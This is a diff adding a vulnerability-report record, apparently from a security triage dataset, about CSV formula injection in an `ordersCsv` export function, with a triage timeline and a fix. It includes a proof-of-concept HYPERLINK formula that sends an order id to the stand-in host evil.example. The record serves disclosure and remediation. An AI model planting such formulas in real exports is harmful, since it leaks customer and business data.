@@ -1,0 +1,27 @@
+id: SDK-019
+title: CSV formula injection in ordersCsv
+vulnerability_information: |
+  `ordersCsv` in `src/receipt.js` quotes cells but leaves a leading `=`, `+`, `-` or `@` in place. Order notes are customer input.
+
+  ```js
+  ordersCsv([{ id: 1, customerName: 'Jim', note: '=HYPERLINK("https://evil.example/?d="&A2,"open")' }])
+  ```
+
+  Opened in a spreadsheet, the note is a live link carrying the order id. Quoting doesn't stop a spreadsheet from evaluating a formula.
+impact: |
+  A customer can send order data out of the staff's spreadsheet with one click.
+timeline:
+  - after: 8h
+    by: team
+    do: state
+    state: triaged
+    message: Confirmed in a spreadsheet. Accepting.
+  - after: 10m
+    by: team
+    do: severity
+    rating: medium
+  - after: 4d
+    by: team
+    do: state
+    state: resolved
+    message: Cells starting with a formula character are prefixed with an apostrophe.
